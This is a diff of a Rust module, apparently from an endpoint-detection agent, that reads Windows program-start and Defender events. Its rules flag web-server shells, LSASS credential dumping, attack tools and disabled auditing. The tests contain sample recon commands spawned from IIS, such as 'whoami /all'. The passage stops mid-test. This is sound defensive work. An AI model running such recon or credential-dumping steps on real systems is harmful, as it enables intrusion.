@@ -1,4 +1,1294 @@
-//! What only Windows tells.
+//! What only Windows tells (extended profile): programs that ended before the
+//! agent looked, copies of the stored passwords, what a web server starts
+//! without a shell, and what Microsoft Defender found or was told to do.
+//!
+//! The rules are pure functions over the events' text, and are tested on
+//! every system. Only `events` asks Windows.
 
-#[allow(dead_code)] // (for the starts from Windows' log)
 pub(super) mod commands;
+#[cfg_attr(not(windows), allow(dead_code))]
+mod defender;
+#[cfg_attr(not(windows), allow(dead_code))]
+mod events;
+#[cfg_attr(not(windows), allow(dead_code))]
+mod starts;
+
+use super::extended::{self, same_program, today, without_numbers};
+use super::procs::{self, norm_name, Captured};
+use super::{rule_active, same_key};
+use crate::config::Config;
+use events::{Aside, Event, Read};
+use serde::{Deserialize, Serialize};
+use starts::Start;
+use std::collections::HashMap;
+use std::time::{Duration, Instant};
+use tripvex_common::{Finding, ProcInfo, Severity};
+
+/// What these rules remember, as part of the agent's state.
+#[derive(Serialize, Deserialize, Default, Clone, Debug)]
+#[serde(default)]
+pub struct Memory {
+    /// The first pass with these rules on is over.
+    learned: bool,
+    defender: defender::Seen,
+    /// Did Windows write down program starts when it was last asked?
+    records: Option<bool>,
+    #[serde(skip)]
+    pub(super) changed: bool,
+}
+
+impl Memory {
+    /// Did Defender find something, and what became of it is not clear yet?
+    pub fn waits(&self) -> bool {
+        self.defender.waits()
+    }
+}
+
+/// These rules know more with the starts from Windows' log.
+const START_RULES: &[&str] = &[
+    starts::SERVICE_RULE,
+    starts::DUMP_RULE,
+    "proc.lolbin",
+    "proc.attack_tool",
+];
+
+/// So many starts are read in a pass, and for so long.
+const MOST_STARTS: usize = 2000;
+const READ_FOR: Duration = Duration::from_secs(1);
+/// A look into the log that takes longer than this is not made at every pass.
+const SLOW: Duration = Duration::from_millis(500);
+/// So many findings of a pass are about programs that have ended.
+const MOST_ENDED: usize = 100;
+const DEFENDER_EVERY: Duration = Duration::from_secs(30);
+/// Defender's own updates start its service again.
+const GONE_FOR: Duration = Duration::from_secs(60);
+const HOURLY: Duration = Duration::from_secs(3600);
+
+/// A process as the process list had it when it was judged.
+struct Listed {
+    start: u64,
+    /// Its command line was known.
+    complete: bool,
+    seen: Instant,
+}
+
+#[cfg_attr(not(windows), allow(dead_code))]
+pub struct Windows {
+    on: bool,
+    last: Option<u64>,
+    next_read: Option<Instant>,
+    /// Reads in a row that did not get to the end.
+    behind: u32,
+    warned: Option<Instant>,
+    /// When it was last seen that the log is still the same.
+    checked: Option<Instant>,
+    security: Aside<Option<Read>>,
+    listed: HashMap<u32, Listed>,
+    /// The last start of each process number, to name parents that are gone.
+    recent: HashMap<u32, (Instant, ProcInfo)>,
+    /// Of the starts of this pass: do they have an administrator's rights?
+    admins: HashMap<(u32, u64), Option<bool>>,
+    policy: Aside<Option<bool>>,
+    asked: Option<Instant>,
+    records: Option<bool>,
+    log: Aside<Option<Read>>,
+    next_defender: Option<Instant>,
+    /// Defender's service was last seen then.
+    protected: Option<Instant>,
+}
+
+/// One start, one finding: what these rules say of one is joined with what the
+/// others say. (On Linux `Extended::fast` does it.)
+pub fn one_per_start<'a>(
+    found: Vec<Finding>,
+    seen: impl Iterator<Item = &'a ProcInfo>,
+) -> Vec<Finding> {
+    const WITH: &[&str] = &[
+        "proc.lolbin",
+        "proc.attack_tool",
+        "proc.ransomware_prep",
+        "proc.suspicious_path",
+    ];
+    let new = [starts::SERVICE_RULE, starts::DUMP_RULE];
+    extended::one_per_start(found, &new, WITH, seen.map(|p| (p.pid, p.start)))
+}
+
+/// Is one of the rules on that go by program starts?
+pub fn wants_starts(cfg: &Config) -> bool {
+    START_RULES.iter().any(|r| rule_active(cfg, r))
+}
+
+/// The folder of Windows, as the agent was told by whoever started it.
+fn root() -> String {
+    std::env::var("SystemRoot").unwrap_or_else(|_| "C:\\Windows".into())
+}
+
+fn due(at: Option<Instant>) -> bool {
+    at.is_none_or(|t| Instant::now() >= t)
+}
+
+#[cfg_attr(not(windows), allow(dead_code))]
+impl Windows {
+    pub fn new(cfg: &Config) -> Windows {
+        Windows {
+            on: cfg!(windows) && wants_starts(cfg),
+            last: None,
+            next_read: None,
+            behind: 0,
+            warned: None,
+            checked: None,
+            security: Aside::default(),
+            listed: HashMap::new(),
+            recent: HashMap::new(),
+            admins: HashMap::new(),
+            policy: Aside::default(),
+            asked: None,
+            records: None,
+            log: Aside::default(),
+            next_defender: None,
+            protected: None,
+        }
+    }
+
+    // ------------------------------------------------------------- starts
+
+    /// Program starts that Windows wrote down since the last pass. To be
+    /// called before the processes are listed: what is not among those has
+    /// ended.
+    pub fn read_starts(&mut self) -> Vec<Event> {
+        if !self.on || !due(self.next_read) {
+            return Vec::new();
+        }
+        if self
+            .asked
+            .is_none_or(|t| t.elapsed() > Duration::from_secs(300))
+        {
+            self.asked = Some(Instant::now());
+            let wait = Duration::from_secs(2);
+            self.records = self.policy.ask(wait, events::records_starts).flatten();
+        }
+        if self.records == Some(false) {
+            self.last = None;
+            return Vec::new();
+        }
+        let began = Instant::now();
+        let query =
+            |after| events::query("Microsoft-Windows-Security-Auditing", "EventID=4688", after);
+        let mut look = |after: u64, newest: bool, most: usize| {
+            let (query, until) = (query(after), began + READ_FOR);
+            let ask = move || events::read("Security", &query, newest, most, until);
+            self.security.ask(READ_FOR * 3, ask).flatten()
+        };
+        let Some(last) = self.last else {
+            // What was before is not looked at.
+            match look(0, true, 1) {
+                Some(r) => self.last = Some(r.events.first().map_or(0, |e| e.record)),
+                None => self.next_read = Some(began + Duration::from_secs(60)),
+            }
+            return Vec::new();
+        };
+        let Some(read) = look(last, false, MOST_STARTS) else {
+            self.next_read = Some(began + Duration::from_secs(60));
+            return Vec::new();
+        };
+        self.last = read.events.iter().map(|e| e.record).max().or(self.last);
+        self.behind = if read.more { self.behind + 1 } else { 0 };
+        if read.events.is_empty() && self.checked.is_none_or(|t| t.elapsed() > HOURLY / 60) {
+            // It may have been cleared, and counts from the beginning again.
+            self.checked = Some(began);
+            let newest = look(0, true, 1).and_then(|r| r.events.first().map(|e| e.record));
+            if newest.is_some_and(|n| n < last) {
+                self.last = Some(0);
+            }
+        }
+        if self.behind >= 3 && self.warned.is_none_or(|t| t.elapsed() > HOURLY) {
+            self.warned = Some(began);
+            crate::warn!("Windows records program starts faster than Tripvex reads them; they are looked at later, and some are lost if the Security log is overwritten first");
+        }
+        let took = began.elapsed();
+        if took > SLOW && !read.more {
+            // (A tenth of the time at most goes into this.)
+            self.next_read = Some(began + took * 10);
+        }
+        read.events
+    }
+
+    /// Those of the starts that have ended, with what is known of who started
+    /// them. The others get what the process list does not say.
+    pub fn ended(&mut self, all: &mut [ProcInfo], wrote: Vec<Event>) -> Vec<Captured> {
+        self.admins.clear();
+        if !self.on {
+            return Vec::new();
+        }
+        for p in all.iter_mut() {
+            // (Java would become a web server by its arguments, which it was
+            // not so far: name it in detect.service_names.)
+            let known = self.listed.get(&p.pid).is_some_and(|l| l.start == p.start);
+            if !known && !matches!(&*norm_name(&p.name), "java" | "jsvc") {
+                procs::ask_kernel(p);
+            }
+        }
+        self.sort(
+            all,
+            wrote.iter().filter_map(starts::start).collect(),
+            std::process::id(),
+        )
+    }
+
+    fn sort(&mut self, all: &mut [ProcInfo], wrote: Vec<Start>, me: u32) -> Vec<Captured> {
+        let now = Instant::now();
+        let at: HashMap<u32, usize> = all.iter().enumerate().map(|(i, p)| (p.pid, i)).collect();
+        let mut out = Vec::new();
+        for s in wrote {
+            let mut p = s.p.clone();
+            let running = at
+                .get(&p.pid)
+                .map(|i| &mut all[*i])
+                .filter(|r| starts::same(r, &p));
+            let listed = self.listed.get(&p.pid).filter(|l| {
+                let start = ProcInfo {
+                    start: l.start,
+                    exe: String::new(),
+                    ..p.clone()
+                };
+                l.start != 0 && starts::same(&start, &p)
+            });
+            if let Some(l) = listed {
+                p.start = l.start;
+            }
+            // Judged as part of the process list, with all there is to know,
+            // or about to be.
+            let known = match (&running, listed) {
+                (_, Some(l)) => l.complete || p.cmdline.is_empty(),
+                (running, None) => running.is_some(),
+            };
+            if let Some(r) = running {
+                p.start = r.start;
+                if r.cmdline.is_empty() {
+                    r.cmdline.clone_from(&p.cmdline);
+                }
+                r.user.clone_from(&p.user);
+            }
+            let ancestors = self.above(&p, &s.parent, all, &at);
+            if self.recent.len() >= 4096 {
+                self.recent
+                    .retain(|_, (t, _)| now.duration_since(*t) < Duration::from_secs(600));
+                if self.recent.len() >= 4096 {
+                    self.recent.clear();
+                }
+            }
+            let short = ProcInfo {
+                cmdline: crate::util::clip(&p.cmdline, 300),
+                ..p.clone()
+            };
+            self.recent.insert(p.pid, (now, short));
+            let mine = |p: &ProcInfo| p.pid == me || p.ppid == me;
+            let own = mine(&p) || ancestors.iter().any(mine);
+            if known || own {
+                continue;
+            }
+            self.admins.insert((p.pid, p.start), s.admin);
+            out.push(Captured {
+                opened: false,
+                p,
+                ancestors,
+                started_by: Vec::new(),
+                program: None,
+                socket: None,
+                pipe: None,
+                memory: Default::default(),
+            });
+        }
+        out
+    }
+
+    /// Up to three parents. The name that Windows wrote down for the first
+    /// wins over a number that somebody else may have by now.
+    fn above(
+        &self,
+        p: &ProcInfo,
+        parent: &str,
+        all: &[ProcInfo],
+        at: &HashMap<u32, usize>,
+    ) -> Vec<ProcInfo> {
+        let mut out: Vec<ProcInfo> = Vec::new();
+        let (mut pid, mut time, mut exe) = (p.ppid, p.start, parent);
+        while out.len() < 3 && pid != 0 && pid != p.pid {
+            let is = |a: &&ProcInfo| {
+                starts::before(a, time)
+                    && (exe.is_empty() || a.exe.is_empty() || a.exe.eq_ignore_ascii_case(exe))
+            };
+            let running = at.get(&pid).map(|i| &all[*i]).filter(is);
+            let Some(a) = running.or_else(|| self.recent.get(&pid).map(|(_, a)| a).filter(is))
+            else {
+                if !exe.is_empty() {
+                    out.push(ProcInfo {
+                        pid,
+                        name: crate::util::basename(exe).into(),
+                        exe: exe.into(),
+                        ..Default::default()
+                    });
+                }
+                break;
+            };
+            (pid, time, exe) = (a.ppid, a.start, "");
+            out.push(a.clone());
+        }
+        out
+    }
+
+    /// Judge what has ended, and what is new in the process list. The rest of
+    /// the process rules have seen the latter already.
+    pub fn judge(
+        &mut self,
+        cfg: &Config,
+        memory: &mut extended::Memory,
+        ended: &[Captured],
+        all: &[ProcInfo],
+    ) -> Vec<Finding> {
+        if !self.on {
+            return Vec::new();
+        }
+        let root = root();
+        let is_lsass = |p: &&ProcInfo| {
+            norm_name(&p.name) == "lsass"
+                && (p.exe.is_empty()
+                    || p.exe
+                        .eq_ignore_ascii_case(&format!("{}\\System32\\lsass.exe", root)))
+        };
+        let host = Host {
+            root: &root,
+            lsass: all.iter().find(is_lsass).map(|p| p.pid),
+            of_system: &procs::system_started,
+        };
+        let me = std::process::id();
+        let mut out = Vec::new();
+        for c in ended {
+            let mut found = procs::evaluate_ended(c, cfg);
+            let above: Vec<&ProcInfo> = c.ancestors.iter().collect();
+            let admin = || self.admins.get(&(c.p.pid, c.p.start)).copied().flatten();
+            found.extend(host.judge(&c.p, &above, cfg, &admin));
+            let seen = self
+                .listed
+                .get(&c.p.pid)
+                .is_some_and(|l| l.start == c.p.start);
+            out.extend(found.into_iter().map(|f| from_the_log(f, c, seen)));
+        }
+        let more = out.len().saturating_sub(MOST_ENDED);
+        if more > 0 {
+            out.sort_by_key(|f| std::cmp::Reverse(f.severity));
+            out.truncate(MOST_ENDED);
+            crate::warn!(
+                "{} more findings about programs that had ended were not reported in this pass",
+                more
+            );
+        }
+        let by_pid: HashMap<u32, &ProcInfo> = all.iter().map(|p| (p.pid, p)).collect();
+        for p in all {
+            if self.listed.get(&p.pid).is_some_and(|l| l.start == p.start) {
+                continue;
+            }
+            let mut above: Vec<&ProcInfo> = Vec::new();
+            let mut child = p;
+            while let Some(a) = by_pid
+                .get(&child.ppid)
+                .filter(|a| a.pid != 0 && above.len() < 3)
+            {
+                if a.pid == p.pid || !starts::before(a, child.start) {
+                    break;
+                }
+                above.push(a);
+                child = a;
+            }
+            if p.pid == me || above.iter().any(|a| a.pid == me) {
+                continue;
+            }
+            out.extend(host.judge(p, &above, cfg, &|| procs::elevated(p.pid)));
+        }
+        self.note(all);
+        let windows = memory.of_windows().0;
+        let learn = !std::mem::replace(&mut windows.learned, true);
+        windows.changed |= learn;
+        if learn {
+            // What was there before these rules is no news.
+            out.retain(|f| f.rule != starts::SERVICE_RULE || memory.tell(f, true));
+            let new = out.iter_mut().filter(|f| f.rule == starts::DUMP_RULE);
+            new.for_each(|f| f.severity = f.severity.min(Severity::Medium));
+        }
+        out.into_iter().map(extended::tidy).collect()
+    }
+
+    fn note(&mut self, all: &[ProcInfo]) {
+        let now = Instant::now();
+        for p in all {
+            let new = Listed {
+                start: p.start,
+                complete: !p.cmdline.is_empty(),
+                seen: now,
+            };
+            match self.listed.get_mut(&p.pid) {
+                // (Its command line is read once.)
+                Some(l) if l.start == p.start => l.seen = now,
+                _ => {
+                    self.listed.insert(p.pid, new);
+                }
+            }
+        }
+        self.listed
+            .retain(|_, l| now.duration_since(l.seen) < Duration::from_secs(120));
+    }
+
+    // ----------------------------------------------------------- Defender
+
+    /// What Defender found, and whether it and Windows' own record of starts
+    /// are still on.
+    pub fn defender(
+        &mut self,
+        cfg: &Config,
+        memory: &mut extended::Memory,
+        all: &[ProcInfo],
+    ) -> Vec<Finding> {
+        let on = |r: &str| rule_active(cfg, r);
+        let (found, off) = (on(defender::FOUND_RULE), on(defender::OFF_RULE));
+        let mut out = Vec::new();
+        if !found {
+            memory.of_windows().0.defender.forget();
+        }
+        if !cfg!(windows) || !found && !off {
+            return out;
+        }
+        if off {
+            out.extend(self.still_on(memory, all, Instant::now(), today()));
+        }
+        if !due(self.next_defender) {
+            return out;
+        }
+        let last = memory.of_windows().0.defender.last;
+        let read = self.look(last);
+        // (It does not exist everywhere: seldom asked for then.)
+        let often = if read.is_some() { 1 } else { 20 };
+        self.next_defender = Some(Instant::now() + often * DEFENDER_EVERY);
+        let (mut events, last) = read.unwrap_or((Vec::new(), last));
+        events.retain(|e| if e.id < 5000 { found } else { off });
+        let (windows, told, daily) = memory.of_windows();
+        windows.changed |= windows.defender.last != last || windows.waits();
+        windows.defender.last = last;
+        let today = today();
+        let tell = defender::Tell {
+            told,
+            room: &mut |rule, severity, user| daily.room(rule, severity, user, today),
+            today,
+        };
+        out.extend(windows.defender.judge(&events, tell));
+        out
+    }
+
+    /// Events of Defender after this record, and the last one now.
+    fn look(&mut self, last: Option<u64>) -> Option<(Vec<Event>, Option<u64>)> {
+        let mut read = |after: u64, newest: bool, most: usize| {
+            let query = events::query(defender::PROVIDER, defender::IDS, after);
+            let until = Instant::now() + READ_FOR;
+            let ask = move || events::read(defender::LOG, &query, newest, most, until);
+            self.log.ask(READ_FOR * 3, ask).flatten()
+        };
+        let newest = read(0, true, 1)?.events.first().map_or(0, |e| e.record);
+        let from = match last {
+            // What was before the agent is not news.
+            None => return Some((Vec::new(), Some(newest))),
+            // The log was cleared.
+            Some(last) if newest < last => 0,
+            Some(last) => last,
+        };
+        if newest == from {
+            return Some((Vec::new(), Some(from)));
+        }
+        let events = read(from, false, 500)?.events;
+        let last = events.iter().map(|e| e.record).max().unwrap_or(from);
+        Some((events, Some(last)))
+    }
+
+    fn still_on(
+        &mut self,
+        memory: &mut extended::Memory,
+        all: &[ProcInfo],
+        now: Instant,
+        today: u64,
+    ) -> Vec<Finding> {
+        let mut out = Vec::new();
+        let memory = memory.of_windows().0;
+        let since = tripvex_common::now();
+        if all.iter().any(is_defender) {
+            self.protected = Some(now);
+            memory.defender.is_on("service");
+        } else if self
+            .protected
+            .is_some_and(|t| now.duration_since(t) >= GONE_FOR)
+        {
+            self.protected = None;
+            memory.changed = true;
+            if memory.defender.goes_off("service", today) {
+                out.push(defender::off(
+                    "Microsoft Defender",
+                    "service",
+                    "its service is gone",
+                    since,
+                ));
+            }
+        }
+        if self.records.is_some() && self.records != memory.records {
+            let stopped = memory.records == Some(true);
+            memory.records = self.records;
+            memory.changed = true;
+            if !stopped {
+                memory.defender.is_on("records");
+            } else if memory.defender.goes_off("records", today) {
+                let mut f = defender::off(
+                    "Windows' security log",
+                    "records",
+                    "Windows no longer records which programs are started",
+                    since,
+                );
+                f.title = "Windows no longer records which programs are started".into();
+                f.detail = "The audit policy for program starts was on, and is off now. Programs that end within a few seconds are not seen any more. Intruders do this before they go on. An administrator or a group policy may have done it as well.".into();
+                out.push(f);
+            }
+        }
+        out
+    }
+}
+
+/// Its service, where only administrators can put it.
+fn is_defender(p: &ProcInfo) -> bool {
+    let e = p.exe.to_ascii_lowercase();
+    let below = |d: &str| e.get(1..).is_some_and(|e| e.starts_with(d));
+    e.ends_with("\\msmpeng.exe")
+        && (below(":\\programdata\\microsoft\\windows defender\\")
+            || below(":\\program files\\windows defender\\"))
+}
+
+/// What the rules need to know of this host.
+struct Host<'a> {
+    /// The folder of Windows.
+    root: &'a str,
+    /// The process id of LSASS.
+    lsass: Option<u32>,
+    /// Did the system start this service?
+    of_system: &'a dyn Fn(&ProcInfo) -> bool,
+}
+
+impl Host<'_> {
+    /// The rules for Windows alone, for one start. `admin`: does it have an
+    /// administrator's rights? (Asked only if it matters.)
+    fn judge(
+        &self,
+        p: &ProcInfo,
+        above: &[&ProcInfo],
+        cfg: &Config,
+        admin: &dyn Fn() -> Option<bool>,
+    ) -> Vec<Finding> {
+        if procs::allowed(p, cfg) {
+            return Vec::new();
+        }
+        let parent = above.first().copied();
+        let service =
+            parent.and_then(|s| starts::service_program(p, s, cfg, self.root, self.of_system));
+        // (Fetched and run at once is worse, and was told.)
+        let saved = || {
+            procs::lolbin(&norm_name(&p.name), &p.cmdline)
+                .is_none()
+                .then(|| starts::saved(p))
+                .flatten()
+        };
+        [service, starts::dump(p, parent, self.lsass, admin), saved()]
+            .into_iter()
+            .flatten()
+            .collect()
+    }
+}
+
+/// A finding about a program that is gone. `seen`: the process list had it as
+/// well, without its command line.
+fn from_the_log(mut f: Finding, c: &Captured, seen: bool) -> Finding {
+    // Known only from a text: that must not cut a host off at critical.
+    f.severity = f.severity.min(Severity::High);
+    let same = f
+        .key
+        .strip_prefix(&f.rule)
+        .is_some_and(|k| k.starts_with("|same|"));
+    if !same && !seen {
+        // (A loop that starts the same a hundred times a second is one.)
+        let parent = c.ancestors.first().map_or("", |a| a.exe.as_str());
+        let what = [
+            &same_program(parent),
+            &same_program(&c.p.exe),
+            &without_numbers(&c.p.cmdline),
+        ];
+        f = f.key(format!("ended|{}", same_key(&what.map(|s| s.as_str()))));
+    }
+    f.detail.push_str(if seen {
+        " Its command line is known only from Windows' own record. It is rated high at most."
+    } else {
+        " It had ended before the agent looked, so this is known only from Windows' own record. It is rated high at most."
+    });
+    f.ev("seen_in", "Windows' record of program starts (event 4688)")
+}
+
+// --------------------------------------------------------- for the operator
+
+/// What `tripvex-agent check` says about the record of program starts, and with
+/// `short` the log when the agent starts.
+pub fn told_by_check(cfg: &Config, short: bool) -> Vec<String> {
+    if !cfg!(windows) || short && !wants_starts(cfg) {
+        return Vec::new();
+    }
+    let key = "HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\Audit";
+    let value = "ProcessCreationIncludeCmdLine_Enabled";
+    let with = crate::util::cmd_stdout("reg", &["query", key, "/v", value]);
+    let mut out = recording(
+        events::records_starts(),
+        with.is_some_and(|o| o.contains("0x1")),
+    );
+    if short && out.len() > 1 {
+        out.truncate(1);
+        out[0].push_str(" (`tripvex-agent check` says how to change that)");
+    } else if !wants_starts(cfg) {
+        out.push("  (Only the extended profile uses them.)".into());
+    }
+    out
+}
+
+fn recording(starts: Option<bool>, with_commands: bool) -> Vec<String> {
+    const COMMANDS: &str = "    reg add HKLM\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\System\\Audit /v ProcessCreationIncludeCmdLine_Enabled /t REG_DWORD /d 1 /f";
+    const PASSWORDS: &str =
+        "  Whoever can read the Security log can then read command lines, also passwords in them.";
+    let lines: &[&str] = match (starts, with_commands) {
+        (Some(true), true) => &["program starts: Windows records them, with command lines"],
+        (Some(true), false) => &[
+            "program starts: Windows records them, but without command lines.",
+            "  To change that, in an administrator's prompt:",
+            COMMANDS,
+            PASSWORDS,
+        ],
+        (Some(false), _) => &[
+            "program starts: Windows does not record them, so commands that end within a few seconds are not seen.",
+            "  To change that, in an administrator's prompt:",
+            "    auditpol /set /subcategory:{0CCE922B-69AE-11D9-BED3-505054503030} /success:enable",
+            COMMANDS,
+            "    wevtutil sl Security /ms:536870912",
+            "  The last line gives the log room (512 MB): the commands of Tripvex alone fill about 100 MB a day.",
+            PASSWORDS,
+            "  In a domain, set both in Group Policy: a local setting is overwritten there.",
+        ],
+        (None, _) => &["program starts: could not find out whether Windows records them"],
+    };
+    lines.iter().map(|l| l.to_string()).collect()
+}
+
+#[cfg(test)]
+mod tests {
+    use super::events::tests::xml;
+    use super::*;
+    use crate::config::Profile;
+
+    const NOON: u64 = 1_798_718_400_000;
+    const WINDIR: &str = r"C:\Windows";
+    const W3WP: &str = r"C:\Windows\System32\inetsrv\w3wp.exe";
+
+    fn extended() -> Config {
+        let mut cfg = Config::default();
+        cfg.detect.profile = Profile::Extended;
+        cfg
+    }
+
+    fn windows() -> Windows {
+        let mut w = Windows::new(&extended());
+        w.on = true;
+        w
+    }
+
+    fn proc(pid: u32, ppid: u32, exe: &str, cmdline: &str, start: u64) -> ProcInfo {
+        ProcInfo {
+            pid,
+            ppid,
+            name: crate::util::basename(exe).into(),
+            exe: exe.into(),
+            cmdline: cmdline.into(),
+            start,
+            ..Default::default()
+        }
+    }
+
+    /// The start of a process, some seconds after noon.
+    fn wrote(pid: u32, ppid: u32, exe: &str, cmdline: &str, parent: &str, secs: u32) -> Event {
+        let time = format!("2026-12-31T12:00:{:02}.0010000Z", secs);
+        let (pid, ppid) = (format!("{:#x}", pid), format!("{:#x}", ppid));
+        let e = xml(
+            "Microsoft-Windows-Security-Auditing",
+            4688,
+            1000 + u64::from(secs),
+            &time,
+            &[
+                ("SubjectUserSid", "S-1-5-82-1"),
+                ("SubjectUserName", "shop"),
+                ("SubjectDomainName", "IIS APPPOOL"),
+                ("NewProcessId", &pid),
+                ("NewProcessName", exe),
+                ("ProcessId", &ppid),
+                ("CommandLine", cmdline),
+                ("TargetUserSid", "S-1-0-0"),
+                ("TargetUserName", "-"),
+                ("TargetDomainName", "-"),
+                ("ParentProcessName", parent),
+                ("MandatoryLabel", "S-1-16-12288"),
+            ],
+        );
+        events::event(&e).unwrap()
+    }
+
+    fn sorted(w: &mut Windows, all: &mut [ProcInfo], events: &[Event]) -> Vec<Captured> {
+        let starts = events.iter().filter_map(starts::start).collect();
+        w.sort(all, starts, 4)
+    }
+
+    fn rules(f: &[Finding]) -> Vec<(&str, Severity)> {
+        f.iter().map(|f| (f.rule.as_str(), f.severity)).collect()
+    }
+
+    /// What the engine makes of it.
+    fn told(cfg: &Config, memory: &mut extended::Memory, found: Vec<Finding>) -> Vec<Finding> {
+        let same = |f: &Finding| f.key.starts_with(&format!("{}|same|", f.rule));
+        let new = found.into_iter().filter(|f| rule_active(cfg, &f.rule));
+        new.filter(|f| !same(f) || memory.tell(f, false)).collect()
+    }
+
+    #[test]
+    fn the_default_profile_reads_nothing() {
+        let mut cfg = Config::default();
+        assert!(!wants_starts(&cfg) && !Windows::new(&cfg).on);
+        let mut w = Windows::new(&cfg);
+        assert!(w.read_starts().is_empty() && w.ended(&mut [], Vec::new()).is_empty());
+        let one = Config::parse("[rules.\"cred.dump\"]\nenabled = true").unwrap();
+        assert!(wants_starts(&one) && wants_starts(&extended()));
+        assert_eq!(Windows::new(&one).on, cfg!(windows));
+        cfg.rules = one.rules;
+        assert!(wants_starts(&cfg));
+        for r in [
+            starts::SERVICE_RULE,
+            starts::DUMP_RULE,
+            defender::FOUND_RULE,
+            defender::OFF_RULE,
+        ] {
+            assert!(!super::super::HIGH_CERTAINTY.contains(&r));
+        }
+    }
+
+    #[test]
+    fn a_start_as_windows_writes_it() {
+        let e = wrote(
+            0x1a2c,
+            0x9c4,
+            r"C:\Windows\System32\whoami.exe",
+            "whoami  /all",
+            W3WP,
+            0,
+        );
+        let s = starts::start(&e).unwrap();
+        assert_eq!((s.p.pid, s.p.ppid, s.p.start), (6700, 2500, NOON + 1));
+        assert_eq!(
+            (s.p.name.as_str(), s.p.cmdline.as_str()),
+            ("whoami.exe", "whoami  /all")
+        );
+        assert_eq!(
+            (s.p.user.as_str(), s.parent.as_str()),
+            (r"IIS APPPOOL\shop", W3WP)
+        );
+        assert_eq!(s.admin, Some(true));
+        // Windows 7: neither the command line nor the parent's name.
+        let old = xml(
+            "P",
+            4688,
+            1,
+            "2026-12-31T12:00:00Z",
+            &[
+                ("SubjectUserSid", "S-1-5-18"),
+                ("SubjectUserName", "HOST$"),
+                ("NewProcessId", "0x10"),
+                ("NewProcessName", r"C:\x.exe"),
+                ("ProcessId", "0x4"),
+            ],
+        );
+        let s = starts::start(&events::event(&old).unwrap()).unwrap();
+        assert_eq!(
+            (s.p.user.as_str(), s.parent.as_str(), s.admin),
+            ("SYSTEM", "", Some(true))
+        );
+        let other = old.replace("S-1-5-18</Data>", "S-1-5-21-1-1001</Data>");
+        assert_eq!(
+            starts::start(&events::event(&other).unwrap())
+                .unwrap()
+                .admin,
+            None
+        );
+        let none = old.replace("0x10", "?");
+        assert!(starts::start(&events::event(&none).unwrap()).is_none());
+    }
+
+    #[test]
+    fn only_what_has_ended_is_judged_from_the_log() {
+        let mut w = windows();
+        let iis = proc(2500, 700, W3WP, "w3wp.exe -ap shop", NOON - 9000);
+        let who = r"C:\Windows\System32\whoami.exe";
+        let ping = r"C:\Windows\System32\ping.exe";
+        let mut all = vec![iis.clone(), proc(31, 2500, ping, "", NOON + 2000)];
+        let ended = sorted(
+            &mut w,
+            &mut all,
+            &[
+                wrote(30, 2500, who, "whoami /all", W3WP, 1),
+                wrote(31, 2500, ping, "ping -t 192.0.2.1", W3WP, 2),
+                // The agent's own, and what those start.
+                wrote(32, 4, who, "whoami", "", 3),
+                wrote(33, 32, who, "whoami", "", 3),
+            ],
+        );
+        assert_eq!(ended.len(), 1);
+        assert_eq!((ended[0].p.pid, ended[0].ancestors[0].pid), (30, 2500));
+        assert_eq!(all[1].cmdline, "ping -t 192.0.2.1", "runs: only filled in");
+        assert_eq!(all[1].user, r"IIS APPPOOL\shop");
+        // The list had it, and it was judged.
+        w.note(&all);
+        let again = |w: &mut Windows| {
+            sorted(
+                w,
+                &mut [iis.clone()],
+                &[wrote(31, 2500, ping, "ping -t 192.0.2.1", W3WP, 2)],
+            )
+        };
+        assert!(again(&mut w).is_empty());
+        // The list had it without its command line, and it is gone.
+        w.listed.get_mut(&31).unwrap().complete = false;
+        let late = again(&mut w);
+        assert_eq!((late.len(), late[0].p.start), (1, NOON + 2000));
+        // Its number was given to another at once.
+        let mut w = windows();
+        let mut all = vec![proc(40, 2500, ping, "", NOON + 5500)];
+        let two = [wrote(40, 2500, who, "whoami", W3WP, 5)];
+        assert_eq!(sorted(&mut w, &mut all, &two)[0].p.exe, who);
+    }
+
+    #[test]
+    fn who_started_what_has_ended() {
+        let mut w = windows();
+        let (cmd, who) = (
+            r"C:\Windows\System32\cmd.exe",
+            r"C:\Windows\System32\whoami.exe",
+        );
+        let names = |c: &Captured| {
+            c.ancestors
+                .iter()
+                .map(|a| a.name.clone())
+                .collect::<Vec<_>>()
+        };
+        // The parent ended too: from the log.
+        let mut all = vec![proc(2500, 700, W3WP, "", NOON - 9000)];
+        let ended = sorted(
+            &mut w,
+            &mut all,
+            &[
+                wrote(50, 2500, cmd, "cmd /c whoami", W3WP, 1),
+                wrote(51, 50, who, "whoami", cmd, 1),
+            ],
+        );
+        assert_eq!(names(&ended[1]), ["cmd.exe", "w3wp.exe"]);
+        // The number of the parent belongs to somebody else by now.
+        let mut other = [proc(60, 1, r"C:\x\other.exe", "", NOON + 9000)];
+        assert_eq!(
+            names(&sorted(&mut w, &mut other, &[wrote(61, 60, who, "whoami", cmd, 2)])[0]),
+            ["cmd.exe"]
+        );
+        assert!(
+            sorted(&mut w, &mut other, &[wrote(62, 60, who, "whoami", "", 3)])[0]
+                .ancestors
+                .is_empty()
+        );
+        // Any number of them.
+        for i in 0..10_000u32 {
+            sorted(
+                &mut w,
+                &mut [],
+                &[wrote(1000 + 4 * i, 9, who, "whoami", "", 4)],
+            );
+        }
+        assert!(w.recent.len() <= 4096);
+    }
+
+    #[test]
+    fn what_has_ended_is_high_at_most() {
+        let cfg = extended();
+        let mut memory = extended::Memory::default();
+        let mut w = windows();
+        let cmd = r"C:\Windows\System32\cmd.exe";
+        let mut all = vec![proc(2500, 700, W3WP, "", NOON - 9000)];
+        assert!(w.judge(&cfg, &mut memory, &[], &all).is_empty());
+        let shell = [wrote(70, 2500, cmd, "cmd /c dir", W3WP, 1)];
+        let ended = sorted(&mut w, &mut all, &shell);
+        let f = w.judge(&cfg, &mut memory, &ended, &all);
+        assert_eq!(rules(&f), [("proc.service_shell", Severity::High)]);
+        assert!(f[0].evidence["seen_in"].contains("4688"));
+        // The same found running is critical, as ever.
+        let by_list = procs::evaluate(&ended[0].p, &[&all[0]], &cfg);
+        assert_eq!(
+            rules(&by_list),
+            [("proc.service_shell", Severity::Critical)]
+        );
+        // An operator who wants it critical has it.
+        let set = Config::parse("[rules.\"proc.service_shell\"]\nseverity = \"critical\"").unwrap();
+        assert_eq!(
+            super::super::apply_rule_overrides(&set, f)[0].severity,
+            Severity::Critical
+        );
+        // A loop of the same is one finding; another command is another.
+        let key = |w: &mut Windows, pid, cmdline: &str, memory: &mut extended::Memory| {
+            let ended = sorted(
+                w,
